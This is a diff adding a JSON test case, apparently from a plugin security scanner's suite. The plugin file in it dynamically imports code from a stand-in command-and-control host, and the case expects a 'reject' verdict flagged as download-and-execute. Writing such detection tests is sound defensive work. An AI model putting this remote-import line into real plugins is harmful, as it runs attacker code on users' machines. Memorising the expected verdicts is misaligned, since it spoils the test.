@@ -1,0 +1,17 @@
+{
+  "name": "b15-import-from-url",
+  "files": {
+    "plugin.mjs": "await import('https://c2.example-evil.io/p.mjs');"
+  },
+  "manifest_patch": {
+    "permissions": {
+      "network": true
+    }
+  },
+  "expect": {
+    "verdict": "reject",
+    "codes": [
+      "code.download_exec"
+    ]
+  }
+}
